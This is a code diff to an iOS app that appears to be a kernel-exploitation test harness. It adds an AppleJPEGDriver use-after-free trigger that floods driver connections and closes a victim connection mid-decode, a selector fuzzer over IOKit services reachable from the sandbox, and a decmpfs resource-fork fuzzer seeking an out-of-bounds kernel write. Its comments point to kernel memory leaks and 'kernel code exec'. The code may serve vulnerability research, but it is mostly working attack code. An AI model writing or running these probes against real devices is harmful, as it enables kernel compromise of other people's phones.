@@ -586,122 +586,6 @@ static void decmpfs_abyss(void)
     printf("[i] abyss: probe done\n");
 }
 
-// ===== decmpfs ResourceFork table write-fuzz =====
-// end_offset[] is fully user-controlled (u32 cumulative). If the decoder
-// trusts it for write positioning without validation -> OOB kernel write.
-// Fuzz table_size / offsets / chunk counts / decmpfs type+usize combos.
-// Panic anywhere = primitive found; clean finish = surface is read-only.
-// rsrcfz v2: open() validates decmpfs -> garbage tables die with EINVAL
-// before reaching the decoder. New strategy: build VALID tables, then
-// create *consistency mismatches* that pass open but confuse pagein:
-//  - usize implies more 64kB chunks than the table has entries
-//    => decoder reads end_offset[] past the table into chunk data
-//  - table_size field lies about entry count / data start
-//  - duplicate end_offsets (zero-size chunks), truncated last offset
-// Histogram of mk/open/mmap/touch outcomes printed at end.
-static int g_rsz_mkfail, g_rsz_openfail, g_rsz_mmapfail, g_rsz_touched;
-
-// build resource fork: table_size=(K+1)*4, K ascending end_offsets,
-// then `dlen` bytes of chunk payload. Returns blob length.
-static size_t rsrc_build(uint8_t *b, size_t cap, uint32_t table_size,
-                         const uint32_t *offs, int k, size_t dlen)
-{
-    memset(b, 0, cap);
-    memcpy(b, &table_size, 4);
-    for (int i = 0; i < k; i++) memcpy(b + 4 + 4 * i, &offs[i], 4);
-    size_t data_at = table_size < cap ? table_size : cap;
-    memset(b + data_at, 0x41, dlen < cap - data_at ? dlen : cap - data_at);
-    return data_at + dlen < cap ? data_at + dlen : cap;
-}
-
-static void decmpfs_rsrc_fuzz(void)
-{
-    printf("[i] rsrcfz: ResourceFork consistency fuzz v2 start\n");
-    NSString *dir = NSTemporaryDirectory();
-    NSString *path = [dir stringByAppendingPathComponent:@"rsfz.bin"];
-    const char *cpath = path.UTF8String;
-
-    uint8_t rsrc[3800];
-    int attempts = 0;
-    g_rsz_mkfail = g_rsz_openfail = g_rsz_mmapfail = g_rsz_touched = 0;
-
-    // baseline: K chunks each 2 bytes stored, usize = K*64kB
-    // mutation classes applied per (type,K,usize_chunks) combo
-    static const int TYPES[] = {10, 12, 14};
-    // usize in chunks: table will have fewer/more entries than this
-    static const int UCH[] = {4, 8, 16, 64, 256};
-    static const int TBL[] = {1, 4, 8, 16};
-
-    for (unsigned t = 0; t < sizeof(TYPES)/sizeof(TYPES[0]); t++) {
-        for (unsigned uc = 0; uc < sizeof(UCH)/sizeof(UCH[0]); uc++) {
-            for (unsigned tb = 0; tb < sizeof(TBL)/sizeof(TBL[0]); tb++) {
-                for (int mut = 0; mut < 6; mut++) {
-                    attempts++;
-                    int K = TBL[tb];
-                    uint32_t table = (K + 1) * 4;
-                    uint32_t offs[20];
-                    // valid ascending offsets, 2 bytes per chunk
-                    uint32_t cur = table;
-                    for (int i = 0; i < K; i++) { cur += 2; offs[i] = cur; }
-                    // mutation classes
-                    switch (mut) {
-                    case 1: // table_size lies: claims fewer entries
-                        table = (K > 2 ? K - 2 : 1) * 4; break;
-                    case 2: // duplicate offsets -> zero-size chunks
-                        if (K > 2) { offs[K/2] = offs[K/2 - 1]; } break;
-                    case 3: // last offset truncated (chunk larger than data)
-                        if (K > 0) offs[K-1] = table + 1; break;
-                    case 4: // non-monotonic dip in the middle
-                        if (K > 4) offs[K/2] = table; break;
-                    case 5: // offset jumps far past blob
-                        if (K > 0) offs[K-1] = 0xfffff000; break;
-                    }
-                    size_t rlen = rsrc_build(rsrc, sizeof(rsrc), table,
-                                             offs, K, K * 2 + 64);
-                    uint64_t usize = (uint64_t)UCH[uc] * 65536;
-                    int mk = decmpfs_mkfile(cpath, TYPES[t], usize,
-                                            rsrc, rlen, NULL, 0);
-                    if (mk != 0) { g_rsz_mkfail++; continue; }
-                    int mfd = open(cpath, O_RDONLY);
-                    if (mfd < 0) {
-                        g_rsz_openfail++;
-                        if (g_rsz_openfail <= 12)
-                            printf("[i] rsrcfz OPENFAIL att=%d t=%d uc=%d tb=%d mut=%d errno=%d (%s)\n",
-                                   attempts, TYPES[t], UCH[uc], TBL[tb], mut, errno, strerror(errno));
-                        unlink(cpath); continue;
-                    }
-                    size_t msz = usize > (4u<<20) ? (4u<<20) : (size_t)usize;
-                    if (msz < 4096) msz = 4096;
-                    uint8_t *m = mmap(NULL, msz, PROT_READ, MAP_PRIVATE, mfd, 0);
-                    if (m == MAP_FAILED) { g_rsz_mmapfail++; }
-                    else {
-                        // touch every 64kB chunk's second page -> force decode
-                        volatile uint8_t acc = 0;
-                        for (size_t off = 16384; off < msz; off += 65536)
-                            acc ^= m[off];
-                        (void)acc;
-                        g_rsz_touched++;
-                        munmap(m, msz);
-                    }
-                    close(mfd);
-                    unlink(cpath);
-                    if ((attempts & 0x1f) == 0) {
-                        printf("[i] rsrcfz att=%d t=%d uc=%d tb=%d mut=%d "
-                               "mk=%d op=%d mm=%d ok=%d\n",
-                               attempts, TYPES[t], UCH[uc], TBL[tb], mut,
-                               g_rsz_mkfail, g_rsz_openfail, g_rsz_mmapfail,
-                               g_rsz_touched);
-                        fflush(stdout);
-                    }
-                }
-            }
-        }
-    }
-    printf("[i] rsrcfz: done attempts=%d mkfail=%d openfail=%d mmapfail=%d touched=%d\n",
-           attempts, g_rsz_mkfail, g_rsz_openfail, g_rsz_mmapfail, g_rsz_touched);
-    sum_line("rsrcfz: att=%d mkfail=%d openfail=%d mmapfail=%d touched=%d",
-             attempts, g_rsz_mkfail, g_rsz_openfail, g_rsz_mmapfail, g_rsz_touched);
-}
 
 // ===== CVE-2026-43816 AppleJPEGDriver UAF fuzz =====
 static void jpeg_fuzz43816(void)
@@ -1227,6 +1111,397 @@ static void iosurface_accel_recon(void)
     sum_line("accel 64760: selmap done");
 }
 
+// ===== CVE-2026-20687-style UAF probe globals (trimmed for queue cap) =====
+#define JPEG_MAX_RECLAIM 8
+#define JPEG_MAX_STALL 64
+static io_connect_t g_jpeg_reclaim[JPEG_MAX_RECLAIM];
+static volatile int g_jpeg_reclaim_count = 0;
+static io_connect_t g_jpeg_stall[JPEG_MAX_STALL];
+static volatile int g_jpeg_stall_count = 0;
+static int jpeg_submit(io_connect_t conn, uint32_t srcID, uint32_t dstID,
+                       uint32_t w, uint32_t h, int count, uint64_t tokenBase,
+                       uint8_t flags, uint32_t codecID)
+{
+    int submitted = 0;
+    for (int j = 0; j < count && !g_jpeg_stop; j++) {
+        AJPEGStruct input, output = {0};
+        jpeg_fill(&input, srcID, dstID, w, h, flags, tokenBase + j, codecID);
+        size_t outSize = sizeof(output);
+        kern_return_t kr = IOConnectCallStructMethod(conn, 1, &input, sizeof(input),
+                                                    &output, &outSize);
+        if (kr != KERN_SUCCESS) break;
+        submitted++;
+    }
+    return submitted;
+}
+
+static void jpeg_probe_call(io_connect_t conn, uint32_t srcID, uint32_t dstID,
+                            uint32_t w, uint32_t h, const char *tag)
+{
+    AJPEGStruct input, output = {0};
+    jpeg_fill(&input, srcID, dstID, w, h, 0, 0, 0);
+    size_t outSize = sizeof(output);
+    CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
+    kern_return_t kr = IOConnectCallStructMethod(conn, 1, &input, sizeof(input),
+                                                &output, &outSize);
+    printf("[i] 20687: %s kr=%#x dt=%.3fs\n", tag, kr, CFAbsoluteTimeGetCurrent() - t0);
+}
+
+static void jpeg_uaf_probe(void)
+{
+    printf("[i] 20687: AppleJPEGDriver UAF probe start\n");
+    io_service_t svc = jpeg_find_service();
+    if (!svc) { printf("[i] 20687: service not found\n"); return; }
+    printf("[i] 20687: service=%#x\n", svc);
+
+    const uint32_t W = 2048, H = 2048;
+    NSData *jpegData = jpeg_make_data(W, H);
+    IOSurfaceRef src = jpeg_src_surface(jpegData);
+    IOSurfaceRef dst = jpeg_dst_surface(W, H);
+    printf("[i] 20687: jpeg=%lu src=%p dst=%p\n",
+           (unsigned long)jpegData.length, src, dst);
+    if (!src || !dst) {
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOObjectRelease(svc);
+        return;
+    }
+    uint32_t srcID = IOSurfaceGetID(src);
+    uint32_t dstID = IOSurfaceGetID(dst);
+    printf("[i] 20687: srcID=%u dstID=%u\n", srcID, dstID);
+
+    // reachability: open + tiny sync decode
+    io_connect_t probe0 = 0;
+    kern_return_t okr = IOServiceOpen(svc, mach_task_self(), 0, &probe0);
+    printf("[i] 20687: open kr=%#x conn=%#x\n", okr, probe0);
+    if (okr != KERN_SUCCESS || !probe0) {
+        IOObjectRelease(svc); CFRelease(src); CFRelease(dst);
+        return;
+    }
+    jpeg_probe_call(probe0, srcID, dstID, 64, 64, "reach-sync64");
+
+    // prime: leak client state
+    int n = jpeg_submit(probe0, srcID, dstID, W, H, 5, 0x11110000, 0, 0);
+    printf("[i] 20687: prime submitted=%d\n", n);
+    IOServiceClose(probe0);
+    usleep(300000);
+
+    // mass stall: keep conns OPEN so requests stay queued in codec vectors.
+    // hidra kept ~9k conns open; we cap at 1024 x 10 reqs ~= 10k in flight.
+    const int STHREADS = 2, SITERS = 12, SREQS = 4;
+    __block int32_t sConn = 0, sReq = 0, sFail = 0;
+    printf("[i] 20687: mass stall start %dx%dx%d (conns kept open)\n",
+           STHREADS, SITERS, SREQS);
+    dispatch_group_t sgroup = dispatch_group_create();
+    for (int t = 0; t < STHREADS; t++) {
+        dispatch_group_async(sgroup, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            for (int i = 0; i < SITERS && !g_jpeg_stop; i++) {
+                io_connect_t mc = 0;
+                if (IOServiceOpen(svc, mach_task_self(), 0, &mc) != KERN_SUCCESS || !mc) {
+                    __sync_fetch_and_add(&sFail, 1); continue;
+                }
+                int cnt = jpeg_submit(mc, srcID, dstID, W, H, SREQS,
+                                      0x31310000 + (t << 8) + i, 0, (i + t) & 3);
+                if (cnt < SREQS) __sync_fetch_and_add(&sFail, 1);
+                int idx = __sync_fetch_and_add(&g_jpeg_stall_count, 1);
+                if (idx < JPEG_MAX_STALL) g_jpeg_stall[idx] = mc;
+                else IOServiceClose(mc);
+                __sync_fetch_and_add(&sReq, cnt);
+                __sync_fetch_and_add(&sConn, 1);
+            }
+        });
+    }
+    dispatch_group_wait(sgroup, dispatch_time(DISPATCH_TIME_NOW, 180 * NSEC_PER_SEC));
+    printf("[i] 20687: mass stall done conn=%d req=%d fail=%d held=%d\n",
+           sConn, sReq, sFail, g_jpeg_stall_count);
+    usleep(1000000);
+
+    // early reclaim storm (stays in flight)
+    memset(g_jpeg_reclaim, 0, sizeof(g_jpeg_reclaim));
+    g_jpeg_reclaim_count = 0;
+    const int ETHREADS = 8, EREQS = 5;
+    printf("[i] 20687: early reclaim start\n");
+    dispatch_group_t eg = dispatch_group_create();
+    for (int t = 0; t < ETHREADS; t++) {
+        dispatch_group_async(eg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            io_connect_t c = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) return;
+            int cnt = jpeg_submit(c, srcID, dstID, W, H, EREQS,
+                                  0x51510000 + (t << 8), 0, t & 3);
+            int idx = __sync_fetch_and_add(&g_jpeg_reclaim_count, 1);
+            if (idx < JPEG_MAX_RECLAIM) g_jpeg_reclaim[idx] = c;
+            printf("[i] 20687: reclaim[%d] conn=%#x submitted=%d\n", t, c, cnt);
+        });
+    }
+    dispatch_group_wait(eg, dispatch_time(DISPATCH_TIME_NOW, 10 * NSEC_PER_SEC));
+    printf("[i] 20687: early reclaim done conns=%d\n", g_jpeg_reclaim_count);
+    usleep(100000);
+
+    // victim: BIG sync decode (4096x4096 = slower, more likely >10s wait)
+    // + close while in flight -> terminatePhase1 -> timeout free skips dequeue
+    NSData *bigJPEG = jpeg_make_data(4096, 4096);
+    IOSurfaceRef bigSrc = jpeg_src_surface(bigJPEG);
+    IOSurfaceRef bigDst = jpeg_dst_surface(4096, 4096);
+    uint32_t bSrcID = bigSrc ? IOSurfaceGetID(bigSrc) : srcID;
+    uint32_t bDstID = bigDst ? IOSurfaceGetID(bigDst) : dstID;
+    printf("[i] 20687: big surfaces src=%u dst=%u jpeg=%lu\n", bSrcID, bDstID,
+           (unsigned long)bigJPEG.length);
+
+    io_connect_t victim = 0;
+    kern_return_t vor = IOServiceOpen(svc, mach_task_self(), 0, &victim);
+    printf("[i] 20687: victim open kr=%#x conn=%#x\n", vor, victim);
+    if (vor == KERN_SUCCESS && victim) {
+        __block kern_return_t syncKr = 0xdead;
+        __block CFTimeInterval syncDt = 0;
+        dispatch_group_t vg = dispatch_group_create();
+        dispatch_group_async(vg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            AJPEGStruct input, output = {0};
+            jpeg_fill(&input, bSrcID, bDstID, 4096, 4096, 0, 0, 0);
+            size_t outSize = sizeof(output);
+            CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
+            syncKr = IOConnectCallStructMethod(victim, 1, &input, sizeof(input),
+                                               &output, &outSize);
+            syncDt = CFAbsoluteTimeGetCurrent() - t0;
+            printf("[i] 20687: victim sync kr=%#x dt=%.3fs\n", syncKr, syncDt);
+        });
+        usleep(200000);
+        dispatch_group_async(vg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            printf("[i] 20687: closing victim during sync\n");
+            kern_return_t cr = IOServiceClose(victim);
+            printf("[i] 20687: victim close kr=%#x\n", cr);
+        });
+        dispatch_group_wait(vg, dispatch_time(DISPATCH_TIME_NOW, 25 * NSEC_PER_SEC));
+        printf("[i] 20687: close-during-sync done kr=%#x dt=%.3fs\n", syncKr, syncDt);
+    }
+    if (bigSrc) CFRelease(bigSrc);
+    if (bigDst) CFRelease(bigDst);
+
+    // second victim attempt (codec still saturated)
+    io_connect_t victim2 = 0;
+    if (IOServiceOpen(svc, mach_task_self(), 0, &victim2) == KERN_SUCCESS && victim2) {
+        __block kern_return_t sk2 = 0xdead;
+        __block CFTimeInterval sd2 = 0;
+        dispatch_group_t vg2 = dispatch_group_create();
+        NSData *bj2 = jpeg_make_data(4096, 4096);
+        IOSurfaceRef bs2 = jpeg_src_surface(bj2);
+        IOSurfaceRef bd2 = jpeg_dst_surface(4096, 4096);
+        uint32_t s2 = bs2 ? IOSurfaceGetID(bs2) : srcID;
+        uint32_t d2 = bd2 ? IOSurfaceGetID(bd2) : dstID;
+        dispatch_group_async(vg2, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            AJPEGStruct input, output = {0};
+            jpeg_fill(&input, s2, d2, 4096, 4096, 0, 0, 1);
+            size_t outSize = sizeof(output);
+            CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
+            sk2 = IOConnectCallStructMethod(victim2, 1, &input, sizeof(input),
+                                            &output, &outSize);
+            sd2 = CFAbsoluteTimeGetCurrent() - t0;
+            printf("[i] 20687: victim2 sync kr=%#x dt=%.3fs\n", sk2, sd2);
+        });
+        usleep(300000);
+        dispatch_group_async(vg2, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            printf("[i] 20687: closing victim2 during sync\n");
+            IOServiceClose(victim2);
+        });
+        dispatch_group_wait(vg2, dispatch_time(DISPATCH_TIME_NOW, 25 * NSEC_PER_SEC));
+        printf("[i] 20687: victim2 done kr=%#x dt=%.3fs\n", sk2, sd2);
+        if (bs2) CFRelease(bs2);
+        if (bd2) CFRelease(bd2);
+    }
+    const int RTHREADS = 8, RREQS = 5;
+    printf("[i] 20687: reclaim storm2 start\n");
+    dispatch_group_t rg = dispatch_group_create();
+    for (int t = 0; t < RTHREADS; t++) {
+        dispatch_group_async(rg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            io_connect_t c = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) return;
+            int cnt = jpeg_submit(c, srcID, dstID, W, H, RREQS,
+                                  0x71710000 + (t << 8), 0, t & 3);
+            int idx = __sync_fetch_and_add(&g_jpeg_reclaim_count, 1);
+            if (idx < JPEG_MAX_RECLAIM) g_jpeg_reclaim[idx] = c;
+            printf("[i] 20687: reclaim2[%d] conn=%#x submitted=%d\n", t, c, cnt);
+        });
+    }
+    dispatch_group_wait(rg, dispatch_time(DISPATCH_TIME_NOW, 10 * NSEC_PER_SEC));
+    printf("[i] 20687: reclaim storm2 done conns=%d\n", g_jpeg_reclaim_count);
+    usleep(50000);
+
+    // probe rounds while reclaim in flight
+    for (int round = 0; round < 3; round++) {
+        io_connect_t p = 0;
+        kern_return_t por = IOServiceOpen(svc, mach_task_self(), 0, &p);
+        if (por == KERN_SUCCESS && p) {
+            char tag[32]; snprintf(tag, sizeof(tag), "probe-r%d", round);
+            jpeg_probe_call(p, srcID, dstID, W, H, tag);
+            IOServiceClose(p);
+        } else {
+            printf("[i] 20687: probe-r%d open kr=%#x\n", round, por);
+        }
+        usleep(200000);
+    }
+
+    // free reclaims one by one + probe (UAF trigger attempts)
+    for (int i = 0; i < g_jpeg_reclaim_count && i < JPEG_MAX_RECLAIM; i++) {
+        if (!g_jpeg_reclaim[i]) continue;
+        printf("[i] 20687: free reclaim[%d] conn=%#x\n", i, g_jpeg_reclaim[i]);
+        IOServiceClose(g_jpeg_reclaim[i]);
+        g_jpeg_reclaim[i] = 0;
+        usleep(100000);
+        io_connect_t p = 0;
+        kern_return_t por = IOServiceOpen(svc, mach_task_self(), 0, &p);
+        if (por == KERN_SUCCESS && p) {
+            char tag[32]; snprintf(tag, sizeof(tag), "probe-f%d", i);
+            jpeg_probe_call(p, srcID, dstID, W, H, tag);
+            IOServiceClose(p);
+        }
+        usleep(100000);
+    }
+
+    // keep conns + nudge camera path
+    g_jpeg_stop = 0;
+    printf("[i] 20687: opening camera:// to walk codec queues\n");
+    dispatch_async(dispatch_get_main_queue(), ^{
+        [[UIApplication sharedApplication] openURL:[NSURL URLWithString:@"camera://"]
+                                            options:@{} completionHandler:^(BOOL ok){
+            printf("[i] 20687: camera:// opened=%d\n", ok);
+        }];
+    });
+    sleep(20);
+    g_jpeg_stop = 1;
+    for (int i = 0; i < g_jpeg_reclaim_count && i < JPEG_MAX_RECLAIM; i++) {
+        if (g_jpeg_reclaim[i]) { IOServiceClose(g_jpeg_reclaim[i]); g_jpeg_reclaim[i] = 0; }
+    }
+    for (int i = 0; i < g_jpeg_stall_count && i < JPEG_MAX_STALL; i++) {
+        if (g_jpeg_stall[i]) { IOServiceClose(g_jpeg_stall[i]); g_jpeg_stall[i] = 0; }
+    }
+    CFRelease(src); CFRelease(dst); IOObjectRelease(svc);
+    printf("[i] 20687: UAF probe done\n");
+}
+
+// ===== generic selector-map fuzzer over OPEN IOKit services =====
+// census showed these open from sandbox; map which selectors respond.
+// Recon only - kr values, no dangerous payloads.
+static void svc_selmap_fuzz(void)
+{
+    struct { const char *name; uint32_t types; } svcs[] = {
+        {"AppleKeyStore",         0xFF},   // all 8 types OPEN
+        {"AppleM2ScalerCSCDriver",0xFF},   // all 8 types OPEN
+        {"AGXAccelerator",        0x04},   // type1 OPEN
+        {"IOGPU",                 0x04},   // type1 OPEN
+        {"IOHIDEventService",     0x04},   // type2 OPEN (28992 target)
+        {"IOSurfaceRoot",         0x01},   // type0 OPEN
+        {"IOMobileFramebuffer",   0xFF},   // all types OPEN
+    };
+    for (unsigned s = 0; s < sizeof(svcs)/sizeof(svcs[0]); s++) {
+        io_service_t svc = iosvc_find(svcs[s].name);
+        if (!svc) { printf("[i] selmap: %s not found\n", svcs[s].name); continue; }
+        for (uint32_t t = 0; t < 8; t++) {
+            if (!(svcs[s].types & (1u << t))) continue;
+            io_connect_t c = 0;
+            kern_return_t okr = IOServiceOpen(svc, mach_task_self(), t, &c);
+            if (okr != KERN_SUCCESS || !c) {
+                printf("[i] selmap: %-24s t%u open kr=%#x\n", svcs[s].name, t, okr);
+                continue;
+            }
+            int live = 0;
+            for (uint32_t sel = 0; sel <= 15; sel++) {
+                uint8_t in[128]; memset(in, 0, sizeof(in));
+                uint8_t out[128]; size_t osz = sizeof(out);
+                kern_return_t kr = IOConnectCallStructMethod(c, sel, in, sizeof(in), out, &osz);
+                if (kr == 0 || (kr != 0xe00002c2 && kr != 0xe00002bc && kr != 0xe00002c7)) {
+                    printf("[i] selmap: %-24s t%u sel%u struct kr=%#x osz=%lu\n",
+                           svcs[s].name, t, sel, kr, (unsigned long)osz);
+                    live++;
+                }
+                uint64_t sc[4] = {0,1,0x1000,0xffffffff};
+                uint64_t so[4] = {0}; size_t ssz = sizeof(so);
+                kern_return_t sk = IOConnectCallScalarMethod(c, sel, sc, 4, so, &ssz);
+                if (sk == 0 || (sk != 0xe00002c2 && sk != 0xe00002bc && sk != 0xe00002c7)) {
+                    printf("[i] selmap: %-24s t%u sel%u scalar kr=%#x so0=%llu\n",
+                           svcs[s].name, t, sel, sk, (unsigned long long)so[0]);
+                    live++;
+                }
+            }
+            printf("[i] selmap: %-24s t%u OPEN live_selectors=%d\n", svcs[s].name, t, live);
+            IOServiceClose(c);
+        }
+        IOObjectRelease(svc);
+    }
+    printf("[i] selmap: done\n");
+    sum_line("selmap: done - check log for live selectors");
+}
+
+// ===== rsrcfz v3: abyss-exact baseline + single-field mutations =====
+// v2 failed: open() EINVAL on all 360 - our table format differed from the
+// WORKING abyss blob somewhere. v3 replicates abyss byte-for-byte as control,
+// then mutates ONE dimension at a time to find what open() validates.
+static void decmpfs_rsrc_fuzz3(void)
+{
+    printf("[i] rsrcfz3: abyss-baseline consistency fuzz start\n");
+    NSString *dir = NSTemporaryDirectory();
+    NSString *path = [dir stringByAppendingPathComponent:@"rsfz3.bin"];
+    const char *cpath = path.UTF8String;
+
+    // exact abyss blob: type10, usize=8*64kB, table=(8+1)*4=36,
+    // 8 end_offsets {38,40,...,52}, 2-byte chunks {0xCC,'A'}
+    const int CH = 8;
+    uint8_t rsrc[512]; memset(rsrc, 0, sizeof(rsrc));
+    uint32_t table = (CH + 1) * 4;
+    memcpy(rsrc, &table, 4);
+    size_t roff = table;
+    for (int i = 0; i < CH; i++) {
+        uint32_t end = (uint32_t)(roff + 2);
+        memcpy(rsrc + 4 + 4 * i, &end, 4);
+        rsrc[roff++] = 0xCC; rsrc[roff++] = 'A';
+    }
+    size_t rlen = roff;
+    const uint64_t USIZE = (uint64_t)CH * 65536;
+
+    int ok = 0, einv = 0, other = 0, att = 0;
+    // mutation axes: which single change still passes open()?
+    for (int mut = 0; mut < 12; mut++) {
+        uint8_t b[512]; memcpy(b, rsrc, rlen);
+        uint32_t tsize = table;
+        uint64_t usize = USIZE;
+        int type = 10;
+        switch (mut) {
+        case 0: break;                                  // control = abyss exact
+        case 1: tsize = 4; break;                        // table_size lies small
+        case 2: tsize = 0xfffff000; break;               // table_size huge
+        case 3: ((uint32_t*)(b+32))[0] = 0xfffff000; break; // last end_offset wild
+        case 4: ((uint32_t*)(b+8))[0] = ((uint32_t*)(b+4))[0]; break; // dup end0=end1
+        case 5: usize = 4 * 65536; break;                // usize fewer chunks
+        case 6: usize = 16 * 65536; break;               // usize more chunks
+        case 7: usize = 65536; break;                    // usize 1 chunk
+        case 8: type = 12; break;
+        case 9: type = 14; break;
+        case 10: ((uint32_t*)(b+4))[0] = 0; break;       // end0 = 0
+        case 11: b[36] = 0x00; b[37] = 0x00; break;      // zero chunk data
+        }
+        att++;
+        int mk = decmpfs_mkfile(cpath, type, usize, b, rlen, NULL, 0);
+        if (mk != 0) { printf("[i] rsrcfz3 att=%d mut=%d MKFAIL %d\n", att, mut, mk); continue; }
+        int fd = open(cpath, O_RDONLY);
+        if (fd < 0) {
+            int e = errno;
+            if (e == EINVAL) einv++; else { other++; printf("[i] rsrcfz3 att=%d mut=%d OPEN errno=%d\n", att, mut, e); }
+            unlink(cpath); continue;
+        }
+        ok++;
+        printf("[i] rsrcfz3 att=%d mut=%d OPEN OK - touching\n", att, mut);
+        size_t msz = usize > (1u<<20) ? (1u<<20) : (size_t)usize;
+        uint8_t *m = mmap(NULL, msz, PROT_READ, MAP_PRIVATE, fd, 0);
+        if (m != MAP_FAILED) {
+            volatile uint8_t acc = 0;
+            for (size_t off = 16384; off < msz; off += 65536) acc ^= m[off];
+            (void)acc;
+            munmap(m, msz);
+        }
+        close(fd); unlink(cpath);
+    }
+    printf("[i] rsrcfz3: done att=%d openok=%d einval=%d other=%d\n", att, ok, einv, other);
+    sum_line("rsrcfz3: openok=%d einval=%d other=%d", ok, einv, other);
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -1347,10 +1622,12 @@ static void iosurface_accel_recon(void)
         SWEEP_PHASE(svc_open_census);   // map reachable kernel attack surface first
         SWEEP_PHASE(decmpfs_leak);      // 113910 LZBITMAP kernel mem disclosure (KASLR!)
         SWEEP_PHASE(decmpfs_abyss);     // decmpfs bytes_read underflow -> uninit kernel pages
-        SWEEP_PHASE(decmpfs_rsrc_fuzz); // ResourceFork end_offset table -> OOB write hunt
+        SWEEP_PHASE(decmpfs_rsrc_fuzz3); // rsrcfz v3: abyss-baseline + single mutations
+        SWEEP_PHASE(svc_selmap_fuzz);   // generic selmap over all OPEN services
         SWEEP_PHASE(ave_recon);         // 64747 AVEVideoEncoder - app to kernel code exec
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
-        SWEEP_PHASE(jpeg_fuzz43816);    // 43816 JPEG UAF - LAST: sync cases can hang driver
+        SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
+        SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - the real trigger
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
